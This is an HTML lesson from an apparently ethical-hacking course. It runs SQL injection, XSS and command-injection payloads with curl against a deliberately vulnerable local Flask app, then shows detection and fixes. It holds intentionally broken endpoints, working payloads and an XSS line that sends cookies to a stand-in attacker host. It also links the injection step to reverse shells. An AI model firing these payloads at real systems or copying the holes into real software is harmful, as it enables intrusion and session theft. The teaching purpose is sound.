@@ -1,0 +1,162 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Injection Payloads from the Terminal · Ethical Edge</title>
+<meta name="description" content="The real SQLi, XSS and command-injection strings attackers paste into fields — fired at your own local Flask app with curl, with the exact responses, then detected and patched.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@500;600;700&family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/report.css">
+</head>
+<body data-lesson="P.2">
+<nav>
+  <div class="nav-in">
+    <a href="index.html" class="brand"><span class="mark">#</span>Ethical&nbsp;Edge</a>
+    <div class="nav-links">
+      <a href="index.html">← Course</a>
+      <a href="practice.html">The Range</a>
+      <a href="labs.html">Code Labs</a>
+      <button class="theme-btn" id="themeBtn" aria-label="Toggle theme">theme</button>
+    </div>
+  </div>
+</nav>
+
+<header class="hero">
+  <div class="wrap">
+    <div class="eyebrow">// Payload Playbook · P.2 · the actual strings</div>
+    <h1>Injection payloads, fired from the terminal</h1>
+    <p class="standfirst">You met SQLi, XSS and command injection as concepts. This is the muscle memory: the actual strings attackers paste into a field, sent with <code>curl</code> at a tiny app on your own laptop, with the real responses printed back. One payload per attack, decoded, then the one-line fix that kills it.</p>
+    <div class="meta"><span>⏱ ~35 min</span><span>🧪 Hands-on: curl vs. local Flask app</span><span>🛡 Detection + fix</span></div>
+  </div>
+</header>
+
+<main>
+<div class="wrap">
+
+<div class="warn"><span>⚖️</span><div><b>Lab only.</b> The app below binds to <code>127.0.0.1</code> and never leaves your machine. These are real payloads; sending them at any site you don't own is illegal. Build your own target, hit your own target.</div></div>
+
+<div class="callout"><span>🧪</span><div><b>Deeper versions in the Code Labs:</b> each attack here has a full vulnerable/patched/test lab. <a href="labs.html#2.2a-sqli">SQLi</a> · <a href="labs.html#2.2b-xss">XSS</a> · <a href="labs.html#2.2c-command-injection">command injection</a>. This lesson is the terminal cheat-sheet that ties them together.</div></div>
+
+<h2>Build the target (Mac)</h2>
+<pre>python3 -m venv inj-lab &amp;&amp; source inj-lab/bin/activate
+pip install flask</pre>
+<p class="label">app.py — three deliberately broken endpoints</p>
+<pre>from flask import Flask, request
+import sqlite3, subprocess
+
+app = Flask(__name__)
+db = sqlite3.connect(":memory:", check_same_thread=False)
+db.executescript("CREATE TABLE users(id,user,pw);"
+    "INSERT INTO users VALUES(1,'admin','s3cret'),(2,'bob','hunter2');")
+
+@app.get("/login")                                  <span class="c"># SQL injection</span>
+def login():
+    u = request.args.get("user",""); p = request.args.get("pw","")
+    q = f"SELECT * FROM users WHERE user='{u}' AND pw='{p}'"   <span class="c"># string-built = broken</span>
+    row = db.execute(q).fetchone()
+    return ("welcome " + row[1]) if row else "nope"
+
+@app.get("/hello")                                  <span class="c"># reflected XSS</span>
+def hello():
+    return f"&lt;h1&gt;Hi {request.args.get('name','')}&lt;/h1&gt;"      <span class="c"># echoed unescaped</span>
+
+@app.get("/ping")                                   <span class="c"># command injection</span>
+def ping():
+    host = request.args.get("host","")
+    out = subprocess.run(f"ping -c1 {host}", shell=True, capture_output=True, text=True)
+    return "&lt;pre&gt;" + out.stdout + out.stderr + "&lt;/pre&gt;"      <span class="c"># shell=True on user input = broken</span>
+
+app.run(port=5000)</pre>
+<p>Start it: <code>python app.py</code>. Leave it running; fire everything below from a second terminal.</p>
+
+<h2>SQL injection — the auth-bypass classic</h2>
+<p class="label">Baseline: a wrong password is rejected</p>
+<pre>curl "http://127.0.0.1:5000/login?user=admin&amp;pw=wrong"
+<span class="c"># → nope</span></pre>
+<p class="label">The payload</p>
+<pre>curl "http://127.0.0.1:5000/login?user=admin&amp;pw=' OR '1'='1"
+<span class="c"># → welcome admin</span></pre>
+<p>You logged in as admin with no password. Here's why — the server built this string:</p>
+<pre>SELECT * FROM users WHERE user='admin' AND pw='' OR '1'='1'</pre>
+<p>Your <code>' OR '1'='1</code> closed the password quote and bolted on a condition that's <em>always true</em>. <code>OR</code> binds loosely, so the whole <code>WHERE</code> is satisfied for the first row. Other members of the same family you'll see constantly:</p>
+<table class="t">
+  <tr><th>Payload</th><th>What it does</th></tr>
+  <tr><td><code>' OR '1'='1</code></td><td>Always-true bypass.</td></tr>
+  <tr><td><code>admin'--</code></td><td>Log in as admin and <strong>comment out</strong> the rest of the query (the password check).</td></tr>
+  <tr><td><code>' UNION SELECT user,pw,3 FROM users--</code></td><td>Glue a second query on to <em>read other tables</em> — the step from bypass to data theft.</td></tr>
+  <tr><td><code>' OR SLEEP(5)--</code></td><td>Blind SQLi: no data comes back, but if the response takes 5s you've confirmed injection by timing alone.</td></tr>
+</table>
+
+<h2>XSS — the string that runs in a victim's browser</h2>
+<p class="label">The payload</p>
+<pre>curl "http://127.0.0.1:5000/hello?name=&lt;script&gt;alert(1)&lt;/script&gt;"
+<span class="c"># → &lt;h1&gt;Hi &lt;script&gt;alert(1)&lt;/script&gt;&lt;/h1&gt;</span></pre>
+<p>Your tag came back <em>inside the HTML, unescaped</em>. In a browser that <code>&lt;script&gt;</code> runs. <code>alert(1)</code> is just the harmless proof-of-concept everyone uses — it means "JavaScript I supplied executed." Swap it and you see what real payloads are for:</p>
+<table class="t">
+  <tr><th>Payload</th><th>Goal</th></tr>
+  <tr><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>Proof it fires.</td></tr>
+  <tr><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td><td>Fires without a <code>&lt;script&gt;</code> tag — slips past filters that only block "script".</td></tr>
+  <tr><td><code>&lt;script&gt;new Image().src='//attacker/c?'+document.cookie&lt;/script&gt;</code></td><td>The real purpose: exfiltrate the victim's session cookie.</td></tr>
+</table>
+<p>That third one is why XSS matters: it steals the logged-in victim's session (tie it back to <a href="labs.html#2.3-sessions">lab 2.3, sessions</a>).</p>
+
+<h2>Command injection — from web request to shell</h2>
+<p class="label">Baseline: a normal ping</p>
+<pre>curl "http://127.0.0.1:5000/ping?host=127.0.0.1"
+<span class="c"># → normal ping output</span></pre>
+<p class="label">The payload</p>
+<pre>curl "http://127.0.0.1:5000/ping?host=127.0.0.1;id"
+<span class="c"># → ping output, THEN: uid=501(you) gid=20(staff) ...</span></pre>
+<p>The app ran <code>ping -c1 127.0.0.1;id</code> in a real shell. The <code>;</code> ends the ping command and starts a second one — <code>id</code> — that you chose. The shell metacharacters that do this are the whole game:</p>
+<table class="t">
+  <tr><th>Separator</th><th>Meaning</th></tr>
+  <tr><td><code>;</code></td><td>Run the next command regardless.</td></tr>
+  <tr><td><code>|</code></td><td>Pipe the first command's output into yours.</td></tr>
+  <tr><td><code>&amp;&amp;</code> / <code>||</code></td><td>Run yours if the first succeeds / fails.</td></tr>
+  <tr><td><code>$(cmd)</code> / <code>&#96;cmd&#96;</code></td><td>Substitute a command's output inline.</td></tr>
+</table>
+<p>Replace <code>id</code> with a reverse-shell one-liner from <a href="payloads-reverse-shells.html">P.1</a> and you've connected the two lessons: injection is stage one, the shell is stage two.</p>
+
+<h2>Detect it (what this looks like in a log)</h2>
+<p>Fire a few payloads, then look at Flask's request log in the app's terminal. The fingerprints jump out: <code>' OR '1'='1</code>, <code>UNION SELECT</code>, <code>&lt;script&gt;</code>, <code>;id</code>, <code>$(</code>. A <strong>Web Application Firewall</strong> matches exactly these patterns. You can see the idea with one grep over a saved log:</p>
+<pre>grep -E "('|union|select|&lt;script|onerror|;|\\\$\\(|\\|)" access.log</pre>
+<p>Important caveat (same as P.1): signatures catch the lazy attempts, not a determined attacker who encodes or splits the payload. A WAF buys time; it is never the real fix.</p>
+
+<h2>Fix it (the real fix, per attack)</h2>
+<table class="t">
+  <tr><th>Attack</th><th>Fix — and why it's total, not a filter</th></tr>
+  <tr><td>SQLi</td><td><strong>Parameterized queries.</strong> <code>db.execute("...WHERE user=? AND pw=?", (u,p))</code>. The database treats <code>u</code>/<code>p</code> as <em>data</em>, never as SQL. <code>' OR '1'='1</code> becomes a literal (nonexistent) password. Theme of the whole injection series: <em>keep data and code separate</em>.</td></tr>
+  <tr><td>XSS</td><td><strong>Escape on output</strong> (template engines do this by default: <code>{{ name }}</code> in Jinja becomes <code>&amp;lt;script&amp;gt;</code>), plus a <strong>Content-Security-Policy</strong> header so injected script won't run even if it slips in.</td></tr>
+  <tr><td>Command injection</td><td><strong>Don't call a shell.</strong> <code>subprocess.run(["ping","-c1",host])</code> — a list, no <code>shell=True</code>. Now <code>host</code> is a single argument; <code>127.0.0.1;id</code> is treated as one weird hostname that simply fails to resolve.</td></tr>
+</table>
+
+<h2>Real-world scenario</h2>
+<p>You're testing a client's "server status" page that lets admins ping a host. You send <code>host=127.0.0.1;id</code> and the response includes <code>uid=0(root)</code> — command injection, running as root. You stop there (you don't need a shell to prove it), screenshot the response, and write it up as critical with the exact request, the exact fix (<code>shell=False</code>, argument list), and a note that the WAF didn't catch it because you URL-encoded the semicolon. That report — reproduce, impact, fix — is the deliverable, not the shell.</p>
+
+<h2>Quick check</h2>
+<details class="q"><summary>1. Why does <code>admin'--</code> log you in without a password?</summary><p>The <code>'</code> closes the username string and <code>--</code> comments out everything after it in the SQL — including the <code>AND pw='...'</code> check. The query becomes "select the admin row," full stop.</p></details>
+<details class="q"><summary>2. A filter blocks the word <code>script</code>. Name an XSS payload that still fires.</summary><p><code>&lt;img src=x onerror=alert(1)&gt;</code> — it executes JavaScript via the <code>onerror</code> handler with no <code>&lt;script&gt;</code> tag at all. This is why blocklists lose and output-escaping + CSP win.</p></details>
+<details class="q"><summary>3. Why does switching to <code>subprocess.run(["ping","-c1",host])</code> kill command injection completely?</summary><p>No shell is involved, so shell metacharacters (<code>;</code>, <code>|</code>, <code>$()</code>) have no meaning. <code>host</code> is passed as one literal argument to the ping binary; <code>127.0.0.1;id</code> is just an invalid hostname.</p></details>
+<details class="q"><summary>Challenge</summary><p>Patch all three endpoints, restart the app, and re-run every payload above. Capture the before/after responses side by side. For the blind-SQLi <code>SLEEP</code> payload, explain why the patched version returns instantly.</p></details>
+
+<h2>Sources</h2>
+<ul class="src">
+  <li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings" target="_blank" rel="noopener">PayloadsAllTheThings — the reference payload collection</a></li>
+  <li><a href="https://owasp.org/www-community/attacks/SQL_Injection" target="_blank" rel="noopener">OWASP — SQL Injection</a></li>
+  <li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">OWASP — XSS Prevention Cheat Sheet</a></li>
+</ul>
+
+<div class="backlinks">
+  <a href="payloads-reverse-shells.html">← P.1 Reverse shells</a>
+  <a href="payloads-recon.html">Next: recon &amp; enumeration payloads →</a>
+</div>
+
+</div>
+</main>
+<footer><div>Payload Playbook P.2 · part of the <a href="index.html">Ethical Edge</a> course.</div></footer>
+<script src="assets/theme.js"></script>
+<script src="assets/progress.js"></script>
+</body>
+</html>
